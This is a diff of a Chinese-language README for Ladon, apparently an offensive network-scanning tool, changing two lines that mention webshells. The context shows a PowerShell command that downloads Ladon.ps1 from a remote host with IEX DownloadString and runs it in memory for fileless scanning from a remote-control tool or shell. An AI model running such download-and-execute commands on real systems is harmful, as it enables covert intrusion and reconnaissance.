@@ -13,14 +13,14 @@ PowerShell版,也可CMD命令行下远程加载内存实现无文件扫描，模
 <img src=https://k8gege.github.io/k8img/Ladon/PowerLadon.gif></img>
 
 #### 0x002 Cmd本地加载
-适用于还没跟上时代的远控或WebShell只支持CMD交互
+适用于还没跟上时代的远控或Shell只支持CMD交互
 ```bash
 > powershell Import-Module .\Ladon.ps1;Ladon OnlinePC
 ```
 <img src=https://k8gege.github.io/k8img/Ladon/ps/CmdPSLadon.gif></img>
 
 #### 0x003 Cmd远程加载
-适用于还没跟上时代的远控或WebShell只支持CMD交互
+适用于还没跟上时代的远控或Shell只支持CMD交互
 ```bash
 > powershell "IEX (New-Object Net.WebClient).DownloadString('http://192.168.1.5:800/Ladon.ps1'); Ladon OnlinePC"
 ```
